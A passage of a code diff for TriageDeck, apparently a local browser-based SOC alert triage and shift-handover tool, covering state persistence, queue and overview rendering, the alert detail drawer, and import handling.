+  const repeatIps = [...externalIps.entries()].filter(([, n]) => n >= 2).sort((a, b) => b[1] - a[1]).slice(0, 5);
+  if (repeatIps.length) {
+    lines.push('## Repeated external sources');
+    lines.push('');
+    for (const [ip, n] of repeatIps) lines.push(`- ${ip} appears in ${n} alerts.`);
+    lines.push('');
+  }
+
+  const top = byRisk[0];
+  lines.push('## Recommended first actions');
+  lines.push('');
+  if (top && (top.status === 'new' || top.status === 'triage' || top.status === 'escalated')) {
+    lines.push(`1. Work ${top.rule} on ${top.host || 'the affected asset'} first (risk ${top.score}, ${top.band}).`);
+  } else if (openByRisk.length) {
+    lines.push(`1. Work ${openByRisk[0].rule} on ${openByRisk[0].host || 'the affected asset'} first (risk ${openByRisk[0].score}).`);
+  } else {
+    lines.push('1. No open alerts carried over. Review the patterns above before closing the shift.');
+  }
+  if (clusters.length) lines.push(`2. Confirm whether the ${clusters[0][0]} alerts are one incident; if they are, merge them into a single case.`);
+  if (breaches.length) lines.push(`${clusters.length ? 3 : 2}. Clear or re-prioritise the ${breaches.length} SLA-breached alert${breaches.length === 1 ? '' : 's'} so the next shift starts clean.`);
+  lines.push('');
+
+  lines.push('## Data notes');
+  lines.push('');
+  lines.push(`- Risk score is computed from severity, asset tier, ATT&CK impact, threat intel, correlation and recency. Full factor breakdown per alert is in the queue.`);
+  lines.push(`- Technique mapping is keyword-based and marked as automatic; an analyst can override any mapping.`);
+  lines.push(`- Generated by TriageDeck. All processing is local to the analyst's browser; no alert data leaves the device.`);
+
+  return lines.join('\n');
+}
+
+/* ---- js/store.js ---- */
+// Local persistence. State lives in this browser only.
+
+const KEY = 'triagedeck.state.v1';
+
+const DEFAULT_SETTINGS = {
+  analyst: '',
+  org: 'Corp Holdings',
+  shiftStart: '06:00',
+  shiftEnd: '14:00',
+  sla: { Critical: 15, High: 60, Medium: 240, Low: 1440, Info: 2880 },
+  crownJewels: ['DC01', 'DC02', 'FS01', 'FIN-SQL01', 'CLOUD-IDP'],
+  knownBad: ['185.220.101.42', '45.9.148.7', '45.155.205.233', '141.98.10.34', '193.32.162.157'],
+  theme: 'dark'
+};
+
+function emptyState() {
+  return {
+    version: 1,
+    settings: { ...DEFAULT_SETTINGS, sla: { ...DEFAULT_SETTINGS.sla }, crownJewels: [...DEFAULT_SETTINGS.crownJewels], knownBad: [...DEFAULT_SETTINGS.knownBad] },
+    alerts: [],
+    source: null,
+    savedAt: null
+  };
+}
+
+function loadState() {
+  try {
+    const raw = localStorage.getItem(KEY);
+    if (!raw) return emptyState();
+    const s = JSON.parse(raw);
+    const base = emptyState();
+    return {
+      ...base,
+      ...s,
+      settings: {
+        ...base.settings,
+        ...(s.settings || {}),
+        sla: { ...base.settings.sla, ...((s.settings || {}).sla || {}) },
+        crownJewels: (s.settings && s.settings.crownJewels) || base.settings.crownJewels,
+        knownBad: (s.settings && s.settings.knownBad) || base.settings.knownBad
+      },
+      alerts: Array.isArray(s.alerts) ? s.alerts : []
+    };
+  } catch (e) {
+    return emptyState();
+  }
+}
+
+function saveState(state) {
+  try {
+    state.savedAt = Date.now();
+    localStorage.setItem(KEY, JSON.stringify(state));
+    return true;
+  } catch (e) {
+    return false;
+  }
+}
+
+function resetState() {
+  try { localStorage.removeItem(KEY); } catch (e) {}
+  return emptyState();
+}
+
+/* ---- js/app.js ---- */
+// TriageDeck — SOC alert triage and shift handover.
+// Vanilla ES modules, no build step, no network calls. All data stays local.
+
+
+
+
+
+
+const $ = sel => document.querySelector(sel);
+const $$ = sel => [...document.querySelectorAll(sel)];
+const esc = s => String(s ?? '').replace(/[&<>"']/g, c => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
+
+const STATUS_LABEL = {
+  'new': 'New',
+  'triage': 'In triage',
+  'escalated': 'Escalated',
+  'closed-tp': 'Closed TP',
+  'closed-fp': 'Closed FP'
+};
+
+const app = {
+  state: loadState(),
+  ui: {
+    tab: 'queue',
+    q: '',
+    sevs: new Set(),
+    status: 'open',
+    tactic: '',
+    sort: 'risk',
+    breached: false,
+    selectedId: null
+  },
+  pendingImport: null
+};
+
+/* ---------------------------------------------------------------- utilities */
+
+function toast(msg, kind = 'info') {
+  const t = $('#toast');
+  t.textContent = msg;
+  t.className = 'toast show ' + kind;
+  clearTimeout(t._timer);
+  t._timer = setTimeout(() => { t.className = 'toast'; }, 3200);
+}
+
+function persist() {
+  const ok = saveState(app.state);
+  const el = $('#save-state');
+  if (el) el.textContent = ok ? 'Saved locally' : 'Could not save';
+}
+
+function now() { return Date.now(); }
+
+function fmtClock(ts) {
+  const d = new Date(ts);
+  return String(d.getHours()).padStart(2, '0') + ':' + String(d.getMinutes()).padStart(2, '0');
+}
+
+function fmtDateTime(ts) {
+  const d = new Date(ts);
+  const p = n => String(n).padStart(2, '0');
+  return `${d.getFullYear()}-${p(d.getMonth() + 1)}-${p(d.getDate())} ${p(d.getHours())}:${p(d.getMinutes())}`;
+}
+
+function alerts() { return app.state.alerts; }
+
+function reselect(id) {
+  const a = alerts().find(x => x.id === id);
+  if (a) rescoreAll(alerts(), app.state.settings, now());
+  return a;
+}
+
+/* ------------------------------------------------------------------ loading */
+
+function loadDemo() {
+  const t = now();
+  const demo = DEMO_ALERTS.map((r, i) => ({
+    id: 'demo-' + String(i + 1).padStart(3, '0'),
+    ts: t - r.min * 60000,
+    rule: r.rule,
+    severity: r.severity,
+    srcIp: r.src,
+    dstIp: r.dst,
+    user: r.user,
+    host: r.host,
+    process: r.process,
+    description: r.description,
+    count: r.count,
+    logsource: r.logsource,
+    status: 'new',
+    assignee: '',
+    notes: [],
+    closedReason: '',
+    techniqueOverride: null,
+    importedAt: t
+  }));
+
+  // A mid-shift demo reads better with a few decisions already made.
+  const close = (idx, status, reason) => {
+    const a = demo.find(x => x.id === 'demo-' + String(idx).padStart(3, '0'));
+    if (a) { a.status = status; a.closedReason = reason; }
+  };
+  close(39, 'closed-fp', 'Confirmed by the user: internal vulnerability scan window.');
+  close(41, 'closed-fp', 'EDR blocked execution; hash clean on VirusTotal.');
+  close(6, 'triage', '');
+
+  app.state.alerts = demo;
+  app.state.source = { type: 'demo', label: 'Demo shift (45 alerts, 10h window)', importedAt: t };
+  rescoreAll(alerts(), app.state.settings, t);
+  app.ui.selectedId = null;
+  persist();
+  renderAll();
+  toast('Demo shift loaded: 45 alerts, 10 hours.', 'ok');
+}
+
+function applyImport(text, label) {
+  const t = now();
+  const res = parseAny(text, { now: t });
+  if (!res.alerts.length) throw new Error('No alerts found in that file');
+  app.state.alerts = res.alerts;
+  app.state.source = { type: 'import', label: label || 'Imported export', importedAt: t, meta: res.meta };
+  rescoreAll(alerts(), app.state.settings, t);
+  app.ui.selectedId = null;
+  persist();
+  renderAll();
+  const missing = res.meta.missingTs;
+  toast(`Imported ${res.alerts.length} alerts${missing ? `, ${missing} without a usable timestamp` : ''}.`, 'ok');
+}
+
+/* ------------------------------------------------------------------- render */
+
+function renderAll() {
+  rescoreAll(alerts(), app.state.settings, now());
+  renderHeader();
+  renderQueue();
+  renderOverview();
+  renderHandover();
+  renderData();
+  if (app.ui.selectedId) {
+    const a = alerts().find(x => x.id === app.ui.selectedId);
+    if (a) renderDrawer(a); else closeDrawer();
+  }
+}
+
+function renderHeader() {
+  const s = app.state.settings;
+  $('#org-name').textContent = s.org || 'SOC';
+  const open = alerts().filter(a => a.status === 'new' || a.status === 'triage' || a.status === 'escalated').length;
+  const badge = $('#queue-badge');
+  badge.textContent = open;
+  badge.classList.toggle('zero', open === 0);
+  const src = app.state.source;
+  const chip = $('#source-chip');
+  if (src) {
+    chip.hidden = false;
+    chip.textContent = src.type === 'demo' ? 'Demo data' : src.label;
+    chip.className = 'chip ' + (src.type === 'demo' ? 'chip-demo' : 'chip-live');
+    chip.title = src.type === 'demo' ? 'Sample data for demonstration. Import your own export to replace it.' : src.label;
+  } else {
+    chip.hidden = true;
+  }
+  $('#shift-label').textContent = `${s.shiftStart || '06:00'}–${s.shiftEnd || '14:00'}`;
+  $('#analyst-label').textContent = s.analyst ? s.analyst : 'Set your name';
+}
+
+function queueList() {
+  const f = app.ui;
+  let list = alerts().slice();
+  if (f.status === 'open') list = list.filter(a => a.status === 'new' || a.status === 'triage' || a.status === 'escalated');
+  else if (f.status !== 'all') list = list.filter(a => a.status === f.status);
+  if (f.sevs.size) list = list.filter(a => f.sevs.has(a.band));
+  if (f.breached) list = list.filter(a => slaState(a, app.state.settings, now()).breached && a.status !== 'closed-tp' && a.status !== 'closed-fp');
+  if (f.tactic) list = list.filter(a => {
+    const t = techniqueInfo(a.techniqueId);
+    return (t.tactics || []).includes(f.tactic);
+  });
+  if (f.q) {
+    const q = f.q.toLowerCase();
+    list = list.filter(a => [a.rule, a.host, a.user, a.description, a.srcIp, a.dstIp, a.techniqueId, a.logsource, a.process]
+      .filter(Boolean).join(' ').toLowerCase().includes(q));
+  }
+  const cmp = {
+    risk: (a, b) => b.score - a.score,
+    newest: (a, b) => b.ts - a.ts,
+    oldest: (a, b) => a.ts - b.ts,
+    severity: (a, b) => BANDS.indexOf(a.band) - BANDS.indexOf(b.band) || b.score - a.score,
+    host: (a, b) => String(a.host).localeCompare(String(b.host))
+  }[f.sort] || ((a, b) => b.score - a.score);
+  return list.sort(cmp);
+}
+
+function renderQueue() {
+  $$('.chipbtn[data-sev]').forEach(b => b.classList.toggle('on', app.ui.sevs.has(b.dataset.sev)));
+  const list = queueList();
+  const all = alerts();
+  const open = all.filter(a => ['new', 'triage', 'escalated'].includes(a.status));
+  const critOpen = open.filter(a => a.band === 'Critical').length;
+  const highOpen = open.filter(a => a.band === 'High').length;
+  const escalated = all.filter(a => a.status === 'escalated').length;
+  const breached = open.filter(a => slaState(a, app.state.settings, now()).breached).length;
+
+  $('#queue-kpis').innerHTML = [
+    kpi('Open alerts', open.length, `${all.length} in window`),
+    kpi('Critical / High open', `${critOpen} / ${highOpen}`, 'risk band'),
+    kpi('Escalated', escalated, 'with IR or a lead'),
+    kpi('Past SLA', breached, breached ? 'needs a decision' : 'all inside target', breached ? 'warn' : '')
+  ].join('');
+
+  $('#queue-count').textContent = `${list.length} shown`;
+  const body = $('#queue-body');
+  if (!list.length) {
+    body.innerHTML = '';
+    $('#queue-empty').hidden = false;
+    $('#queue-empty').innerHTML = all.length
+      ? `<strong>No alerts match these filters.</strong><p>Clear the search or switch status back to open.</p>`
+      : `<strong>No alerts yet.</strong><p>Import a SIEM export or load the demo shift to see the workflow.</p>
+         <div class="empty-actions"><button class="btn primary" data-act="import">Import export</button>
+         <button class="btn" data-act="demo">Load demo shift</button></div>`;
+    return;
+  }
+  $('#queue-empty').hidden = true;
+
+  body.innerHTML = list.map(a => {
+    const sla = slaState(a, app.state.settings, now());
+    const t = techniqueInfo(a.techniqueId);
+    const sel = a.id === app.ui.selectedId ? ' selected' : '';
+    return `<tr data-id="${a.id}" class="row band-${a.band.toLowerCase()}${sel}">
+      <td class="col-risk">
+        <div class="risk-cell">
+          <span class="risk-num">${a.score}</span>
+          <span class="risk-bar"><i style="width:${a.score}%;background:${BAND_COLOR[a.band]}"></i></span>
+        </div>
+      </td>
+      <td><span class="pill sev-${a.band.toLowerCase()}">${a.band}</span></td>
+      <td class="col-time"><span title="${esc(fmtDateTime(a.ts))}">${fmtClock(a.ts)}</span>
+        <em class="${sla.breached && !a.status.startsWith('closed') ? 'over' : ''}">${fmtAge(sla.age)}</em></td>
+      <td class="col-rule"><span class="rule">${esc(a.rule)}</span>
+        <em class="logsrc">${esc(a.logsource || '')}</em></td>
+      <td class="mono">${esc(a.host || '—')}</td>
+      <td class="mono dim">${esc(a.user || '—')}</td>
+      <td class="col-tech">${a.techniqueId
+        ? `<span class="tech" title="${esc(t.name)}">${esc(a.techniqueId)}</span><em>${esc((t.tactics[0] && TACTICS[t.tactics[0]] ? TACTICS[t.tactics[0]].short : ''))}</em>`
+        : '<span class="dim">unmapped</span>'}</td>
+      <td><span class="status st-${a.status}">${STATUS_LABEL[a.status]}</span></td>
+    </tr>`;
+  }).join('');
+}
+
+function kpi(label, value, sub, kind = '') {
+  return `<div class="kpi ${kind}"><span class="kpi-label">${esc(label)}</span>
+    <span class="kpi-value">${esc(value)}</span><span class="kpi-sub">${esc(sub || '')}</span></div>`;
+}
+
+/* ----------------------------------------------------------------- overview */
+
+function renderOverview() {
+  const all = alerts();
+  const t = now();
+  if (!all.length) {
+    $('#view-overview').innerHTML = `<div class="panel empty-panel"><strong>Nothing to chart yet.</strong>
+      <p>Load the demo shift or import an export.</p>
+      <div class="empty-actions"><button class="btn primary" data-act="import">Import export</button>
+      <button class="btn" data-act="demo">Load demo shift</button></div></div>`;
+    return;
+  }
+  const open = all.filter(a => ['new', 'triage', 'escalated'].includes(a.status));
+  const lastHour = all.filter(a => t - a.ts <= 3600000).length;
+  const median = (() => {
+    const s = open.map(a => a.score).sort((x, y) => x - y);
+    if (!s.length) return 0;
+    const m = Math.floor(s.length / 2);
+    return s.length % 2 ? s[m] : Math.round((s[m - 1] + s[m]) / 2);
+  })();
+
+  const sevCounts = BANDS.map(b => ({ b, n: all.filter(a => a.band === b).length }));
+  const maxSev = Math.max(1, ...sevCounts.map(s => s.n));
+
+  const tacticCounts = Object.entries(TACTICS).map(([id, t2]) => ({
+    id, name: t2.name,
+    n: all.filter(a => (techniqueInfo(a.techniqueId).tactics || []).includes(id)).length
+  })).filter(x => x.n > 0).sort((a, b) => b.n - a.n);
+  const maxTactic = Math.max(1, ...tacticCounts.map(x => x.n));
+
+  const hosts = new Map();
+  for (const a of all) {
+    if (!a.host) continue;
+    const cur = hosts.get(a.host) || { n: 0, max: 0 };
+    cur.n++; cur.max = Math.max(cur.max, a.score);
+    hosts.set(a.host, cur);
+  }
+  const topHosts = [...hosts.entries()].sort((a, b) => b[1].n - a[1].n || b[1].max - a[1].max).slice(0, 6);
+
+  // Volume by hour over the alert window.
+  const span = Math.max(3600000, t - Math.min(...all.map(a => a.ts)));
+  const buckets = Math.min(24, Math.max(6, Math.round(span / 3600000)));
+  const width = 100 / buckets;
+  const bucketCounts = new Array(buckets).fill(0);
+  for (const a of all) {
+    const idx = Math.min(buckets - 1, Math.max(0, Math.floor(((a.ts - (t - span)) / span) * buckets)));
+    bucketCounts[idx]++;
+  }
+  const maxBucket = Math.max(1, ...bucketCounts);
+  const bars = bucketCounts.map((n, i) => {
+    const h = Math.round((n / maxBucket) * 56);
+    return `<rect x="${(i * width).toFixed(2)}" y="${64 - h}" width="${(width * 0.72).toFixed(2)}" height="${h}" rx="0.6" fill="#2dd4bf" opacity="${0.35 + 0.65 * (n / maxBucket)}"></rect>`;
+  }).join('');
+
+  $('#view-overview').innerHTML = `
+    <div class="kpi-row">
+      ${kpi('Open alerts', open.length, 'new, in triage or escalated')}
+      ${kpi('Median open risk', median, '0-100 model score')}
+      ${kpi('Last 60 minutes', lastHour, 'arrival rate')}
+      ${kpi('Mapped to ATT&CK', `${all.filter(a => a.techniqueId).length}/${all.length}`, 'keyword + analyst override')}
+    </div>
+    <div class="grid-2">
+      <div class="panel">
+        <h3>Risk bands</h3>
+        <div class="barlist">
+          ${sevCounts.map(s => `<div class="barrow">
+            <span class="barlabel"><i class="dot" style="background:${BAND_COLOR[s.b]}"></i>${s.b}</span>
+            <span class="bartrack"><i style="width:${(s.n / maxSev) * 100}%;background:${BAND_COLOR[s.b]}"></i></span>
+            <span class="barval">${s.n}</span></div>`).join('')}
+        </div>
+        <h3 class="mt">Alert volume</h3>
+        <svg class="spark" viewBox="0 0 100 64" preserveAspectRatio="none" role="img" aria-label="Alert volume over the shift">
+          <line x1="0" y1="63" x2="100" y2="63" stroke="#22303f" stroke-width="0.5"></line>
+          ${bars}
+        </svg>
+        <p class="caption">${buckets} hourly buckets across the loaded window. Peak ${maxBucket} alerts in one hour.</p>
+      </div>
+      <div class="panel">
+        <h3>ATT&CK tactics present</h3>
+        <div class="barlist">
+          ${tacticCounts.length ? tacticCounts.map(x => `<div class="barrow">
+            <span class="barlabel">${esc(x.name)}</span>
+            <span class="bartrack"><i style="width:${(x.n / maxTactic) * 100}%;background:#7c9cff"></i></span>
+            <span class="barval">${x.n}</span></div>`).join('') : '<p class="dim">No techniques mapped yet.</p>'}
+        </div>
+        <h3 class="mt">Busiest assets</h3>
+        <ul class="plainlist">
+          ${topHosts.map(([h, v]) => `<li><span class="mono">${esc(h)}</span><span class="dim">${v.n} alerts · peak risk ${v.max}</span></li>`).join('') || '<li class="dim">No hosts on these alerts.</li>'}
+        </ul>
+      </div>
+    </div>`;
+}
+
+/* ----------------------------------------------------------------- handover */
+
+function renderHandover() {
+  const all = alerts();
+  const md = all.length
+    ? buildBrief(all, app.state.settings, { now: now(), sourceLabel: app.state.source ? app.state.source.label : 'SIEM alert export' })
+    : '';
+  const note = app.state.settings.shiftNote || '';
+  $('#view-handover').innerHTML = `
+    <div class="panel">
+      <div class="panel-head">
+        <div>
+          <h3>Shift handover brief</h3>
+          <p class="caption">Generated from the current queue: open items, escalations, closures, patterns and next actions.</p>
+        </div>
+        <div class="row-actions">
+          <button class="btn" data-act="copy-brief" ${md ? '' : 'disabled'}>Copy Markdown</button>
+          <button class="btn primary" data-act="download-brief" ${md ? '' : 'disabled'}>Download .md</button>
+        </div>
+      </div>
+      <label class="field">
+        <span>Your note for the next shift (optional, appended to the brief)</span>
+        <textarea id="shift-note" rows="2" placeholder="e.g. waiting on the network team to confirm the VPN source block">${esc(note)}</textarea>
+      </label>
+      <pre class="brief" id="brief-text">${md ? esc(md + (note ? `\n\n## Analyst note\n\n${note}` : '')) : 'Load alerts to generate a brief.'}</pre>
+    </div>`;
+}
+
+/* --------------------------------------------------------------------- data */
+
+function renderData() {
+  const s = app.state.settings;
+  const src = app.state.source;
+  $('#view-data').innerHTML = `
+    <div class="grid-2">
+      <div class="panel">
+        <h3>Ingest</h3>
+        <p class="caption">CSV or JSON export from any SIEM, EDR or log platform. Column names are matched automatically and you can correct the mapping before import.</p>
+        <div class="row-actions">
+          <button class="btn primary" data-act="import">Import export</button>
+          <button class="btn" data-act="download-sample">Download sample CSV</button>
+          <button class="btn" data-act="demo">Load demo shift</button>
+        </div>
+        <h3 class="mt">Current data</h3>
+        <ul class="plainlist">
+          <li><span>Source</span><span class="dim">${esc(src ? src.label : 'none')}</span></li>
+          <li><span>Alerts</span><span class="dim">${alerts().length}</span></li>
+          <li><span>Loaded</span><span class="dim">${src ? fmtDateTime(src.importedAt) : '—'}</span></li>
+        </ul>
+        <div class="row-actions mt">
+          <button class="btn" data-act="export-state">Export workspace JSON</button>
+          <label class="btn filebtn">Import workspace JSON<input type="file" id="state-file" accept="application/json"></label>
+        </div>
+      </div>
+      <div class="panel">
+        <h3>Workspace settings</h3>
+        <div class="field-row">
+          <label class="field"><span>Analyst</span><input id="set-analyst" value="${esc(s.analyst)}" placeholder="Your name"></label>
+          <label class="field"><span>Organisation</span><input id="set-org" value="${esc(s.org)}"></label>
+        </div>
+        <div class="field-row">
+          <label class="field"><span>Shift start</span><input id="set-shift-start" value="${esc(s.shiftStart)}" placeholder="06:00"></label>
+          <label class="field"><span>Shift end</span><input id="set-shift-end" value="${esc(s.shiftEnd)}" placeholder="14:00"></label>
+        </div>
+        <div class="field-row">
+          ${BANDS.map(b => `<label class="field slim"><span>${b} SLA (min)</span><input id="set-sla-${b}" type="number" min="1" value="${esc(s.sla[b])}"></label>`).join('')}
+        </div>
+        <label class="field"><span>Crown-jewel assets (one per line) — these drive the asset factor</span>
+          <textarea id="set-crown" rows="4">${esc((s.crownJewels || []).join('\n'))}</textarea></label>
+        <label class="field"><span>Known-bad IPs (one per line) — threat-intel factor</span>
+          <textarea id="set-bad" rows="3">${esc((s.knownBad || []).join('\n'))}</textarea></label>
+        <div class="row-actions">
+          <button class="btn primary" data-act="save-settings">Save settings</button>
+          <button class="btn danger" data-act="reset">Reset workspace</button>
+        </div>
+      </div>
+    </div>`;
+}
+
+/* ------------------------------------------------------------------- drawer */
+
+function renderDrawer(a) {
+  const drawer = $('#drawer');
+  const t = techniqueInfo(a.techniqueId);
+  const sla = slaState(a, app.state.settings, now());
+  const url = attackUrl(a.techniqueId);
+  const tactics = (t.tactics || []).map(x => (TACTICS[x] || {}).name || x).join(', ');
+  const steps = (t.steps || []).map(s => `<li>${esc(s)}</li>`).join('');
+  const factorRows = (a.factors || []).map(f => `
+    <div class="factor">
+      <span class="f-label">${esc(f.label)}</span>
+      <span class="f-track"><i style="width:${(f.points / f.max) * 100}%"></i></span>
+      <span class="f-pts">${f.points}<em>/${f.max}</em></span>
+      <span class="f-detail">${esc(f.detail)}</span>
+    </div>`).join('');
+
+  drawer.innerHTML = `
+    <div class="drawer-head">
+      <div>
+        <span class="pill sev-${a.band.toLowerCase()}">${a.band} · ${a.score}</span>
+        <h2>${esc(a.rule)}</h2>
+        <p class="caption">${esc(a.logsource || 'unknown source')} · ${esc(fmtDateTime(a.ts))} · ${fmtAge(sla.age)} old${sla.breached ? ` · <span class="over">SLA ${sla.target}m breached</span>` : ` · inside ${sla.target}m SLA`}</p>
+      </div>
+      <button class="btn icon" data-act="close-drawer" aria-label="Close">×</button>
+    </div>
+
+    <div class="drawer-body">
+      <div class="meta-grid">
+        ${meta('Host', a.host)}${meta('User', a.user)}${meta('Source IP', a.srcIp)}${meta('Destination', a.dstIp)}
+        ${meta('Process', a.process)}${meta('Events', a.count)}
+      </div>
+
+      <p class="desc">${esc(a.description || 'No description on this alert.')}</p>
+
+      <section>
+        <h4>Why this risk score</h4>
+        <div class="factors">${factorRows}</div>
+      </section>
+
+      <section>
+        <h4>MITRE ATT&amp;CK</h4>
+        ${a.techniqueId ? `
+          <div class="tech-card">
+            <div class="tech-head">
+              <span class="tech-id">${esc(a.techniqueId)}</span>
+              <span class="tech-name">${esc(t.name)}</span>
+              ${url ? `<a class="link" href="${url}" target="_blank" rel="noopener">ATT&CK ↗</a>` : ''}
+            </div>
+            <p class="caption">Tactic: ${esc(tactics || 'n/a')} · mapped ${a.techniqueAuto ? 'automatically' : 'by the analyst'}${a.techniqueWhy ? ` · ${esc(a.techniqueWhy)}` : ''}</p>
+            ${t.summary ? `<p>${esc(t.summary)}</p>` : ''}
+            ${t.detection ? `<p class="caption"><strong>Detection signal:</strong> ${esc(t.detection)}</p>` : ''}
+            ${steps ? `<ol class="steps">${steps}</ol>` : ''}
+          </div>` : `<p class="dim">No technique mapped. Choose one below if the alert clearly matches a technique.</p>`}
+        <label class="field slim">
+          <span>Override technique</span>
+          <select id="tech-override">
+            <option value="">— none —</option>
+            ${Object.entries(TECHNIQUES).map(([id, tt]) => `<option value="${id}" ${id === a.techniqueId ? 'selected' : ''}>${id} · ${esc(tt.name)}</option>`).join('')}
+          </select>
+        </label>
+      </section>
+
+      <section>
+        <h4>Decision</h4>
+        <div class="row-actions wrap">
+          ${['new', 'triage', 'escalated', 'closed-tp', 'closed-fp'].map(s => `<button class="btn small ${a.status === s ? 'active' : ''}" data-status="${s}">${STATUS_LABEL[s]}</button>`).join('')}
+        </div>
+        <label class="field slim"><span>Closure or escalation reason</span>
+          <input id="close-reason" value="${esc(a.closedReason || '')}" placeholder="e.g. confirmed phishing campaign, mailbox rule removed"></label>
+        <label class="field slim"><span>Note</span>
+          <div class="note-row"><input id="note-input" placeholder="What you checked, what you found">
+          <button class="btn small" data-act="add-note">Add</button></div></label>
+        <ul class="notes">${(a.notes || []).map(n => `<li><em>${fmtClock(n.ts)}</em> ${esc(n.text)}</li>`).join('') || '<li class="dim">No notes yet.</li>'}</ul>
+      </section>
+
+      <details class="raw">
+        <summary>Raw event</summary>
+        <pre>${esc(JSON.stringify({
+          rule: a.rule, time: new Date(a.ts).toISOString(), severity: a.severity,
+          source_ip: a.srcIp, destination: a.dstIp, user: a.user, host: a.host,
+          process: a.process, event_count: a.count, log_source: a.logsource,
+          description: a.description, technique: a.techniqueId, risk: a.score, band: a.band
+        }, null, 2))}</pre>
+      </details>
+    </div>`;
+
+  drawer.hidden = false;
+  drawer.classList.add('open');
+  document.body.classList.add('drawer-open');
+}
+
+function meta(label, value) {
+  return `<div class="meta"><span>${esc(label)}</span><em>${esc(value || '—')}</em></div>`;
+}
+
+function closeDrawer() {
+  const d = $('#drawer');
+  d.classList.remove('open');
+  d.hidden = true;
+  document.body.classList.remove('drawer-open');
+  app.ui.selectedId = null;
+  $$('#queue-body tr.selected').forEach(r => r.classList.remove('selected'));
+}
+
+function openDrawer(id) {
+  const a = alerts().find(x => x.id === id);
+  if (!a) return;
+  app.ui.selectedId = id;
+  if (a.status === 'new') { a.status = 'triage'; persist(); renderQueue(); renderHeader(); }
+  renderDrawer(a);
+  $$('#queue-body tr').forEach(r => r.classList.toggle('selected', r.dataset.id === id));
+}
+
+/* ------------------------------------------------------------------ actions */
+
+function setStatus(id, status) {
+  const a = alerts().find(x => x.id === id);
+  if (!a) return;
+  const reasonEl = $('#close-reason');
+  a.status = status;
+  if (reasonEl) a.closedReason = reasonEl.value.trim();
+  persist();
+  renderQueue(); renderHeader(); renderHandover();
+  if (app.ui.selectedId === id) renderDrawer(a);
+  toast(`${a.rule} → ${STATUS_LABEL[status]}`, 'ok');
+}
+
+function addNote(id) {
+  const a = alerts().find(x => x.id === id);
+  const input = $('#note-input');
+  if (!a || !input || !input.value.trim()) return;
+  a.notes = a.notes || [];
+  a.notes.push({ ts: now(), text: input.value.trim() });
+  persist();
+  renderDrawer(a);
+  renderHandover();
+}
+
+function copyText(text) {
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    return navigator.clipboard.writeText(text).then(() => true).catch(() => fallbackCopy(text));
+  }
+  return Promise.resolve(fallbackCopy(text));
+}
+
+function fallbackCopy(text) {
+  const ta = document.createElement('textarea');
+  ta.value = text;
+  document.body.appendChild(ta);
+  ta.select();
+  let ok = false;
+  try { ok = document.execCommand('copy'); } catch (e) { ok = false; }
+  document.body.removeChild(ta);
+  return ok;
+}
+
+function download(name, text, type = 'text/plain') {
+  const blob = new Blob([text], { type: type + ';charset=utf-8' });
+  const url = URL.createObjectURL(blob);
+  const a = document.createElement('a');
+  a.href = url; a.download = name;
+  document.body.appendChild(a);
+  a.click();
+  document.body.removeChild(a);
+  setTimeout(() => URL.revokeObjectURL(url), 2000);
+}
+
+function openImport() {
+  app.pendingImport = null;
+  $('#modal-import').hidden = false;
+  $('#import-text').value = '';
+  $('#import-preview').innerHTML = '';
+  $('#import-run').disabled = true;
+  $('#import-text').focus();
+}
+
+function closeImport() {
+  $('#modal-import').hidden = true;
+}
+
+function previewImport(text, label) {
+  let res;
+  try {
+    res = parseAny(text, { now: now() });
+  } catch (e) {
+    $('#import-preview').innerHTML = `<p class="error">${esc(e.message)}</p>`;
+    $('#import-run').disabled = true;
+    return;
+  }
+  app.pendingImport = { text, label };
+  const m = res.meta;
+  const mapping = CANON_FIELDS.map(f => `
+    <label class="field slim"><span>${f.label}</span>
+      <select data-map="${f.key}">
+        <option value="">— none —</option>
+        ${m.headers.map(h => `<option value="${esc(h)}" ${m.mapping[f.key] === h ? 'selected' : ''}>${esc(h)}</option>`).join('')}
+      </select></label>`).join('');
+  $('#import-preview').innerHTML = `
+    <div class="import-summary">
+      <strong>${res.alerts.length} alerts detected</strong> in ${m.format.toUpperCase()} · ${m.headers.length} columns${m.missingTs ? ` · <span class="over">${m.missingTs} rows had no usable timestamp</span>` : ''}
+    </div>
+    <div class="map-grid">${mapping}</div>`;
+  $('#import-run').disabled = false;
+  $('#import-run').textContent = `Import ${res.alerts.length} alerts`;
+  $('#modal-import').dataset.label = label || '';
+}
+
+/* -------------------------------------------------------------------- init */
+
+function setTab(tab) {
+  app.ui.tab = tab;
+  $$('.tab').forEach(b => b.classList.toggle('active', b.dataset.tab === tab));
+  $$('.view').forEach(v => v.classList.toggle('hidden', v.id !== 'view-' + tab));
+  if (tab === 'handover') renderHandover();
+  if (tab === 'overview') renderOverview();
+}
+
+function bind() {
+  document.addEventListener('click', e => {
+    const tab = e.target.closest('.tab');
+    if (tab) { setTab(tab.dataset.tab); return; }
+    const row = e.target.closest('#queue-body tr');
+    if (row) { openDrawer(row.dataset.id); return; }
+    const sevBtn = e.target.closest('[data-sev]');
+    if (sevBtn) {
+      const s = sevBtn.dataset.sev;
+      if (app.ui.sevs.has(s)) app.ui.sevs.delete(s); else app.ui.sevs.add(s);
+      sevBtn.classList.toggle('on', app.ui.sevs.has(s));
+      renderQueue();
+      return;
+    }
+    const act = e.target.closest('[data-act]');
+    if (act) {
+      const a = act.dataset.act;
+      if (a === 'import') openImport();
+      else if (a === 'demo') loadDemo();
+      else if (a === 'close-drawer') closeDrawer();
+      else if (a === 'add-note') addNote(app.ui.selectedId);
+      else if (a === 'copy-brief') {
+        const txt = $('#brief-text').textContent;
+        copyText(txt).then(ok => toast(ok ? 'Brief copied to clipboard.' : 'Copy failed — select the text manually.', ok ? 'ok' : 'warn'));
+      } else if (a === 'download-brief') {
+        download(`handover-${new Date().toISOString().slice(0, 10)}.md`, $('#brief-text').textContent, 'text/markdown');
+      } else if (a === 'download-sample') {
+        download('siem-export-sample.csv', toCSV(demoAsAlerts()), 'text/csv');
+      } else if (a === 'export-state') {
+        download('triagedeck-workspace.json', JSON.stringify(app.state, null, 2), 'application/json');
+      } else if (a === 'save-settings') {
+        saveSettings();
+      } else if (a === 'reset') {
+        if (confirm('Reset the workspace? Alerts, notes and settings in this browser are cleared.')) {
+          app.state = resetState();
+          app.ui.selectedId = null;
+          renderAll();
+          toast('Workspace reset.', 'ok');
+        }
+      }
+      return;
+    }
+    const statusBtn = e.target.closest('[data-status]');
+    if (statusBtn && app.ui.selectedId) { setStatus(app.ui.selectedId, statusBtn.dataset.status); return; }
+  });
+
+  // Filters
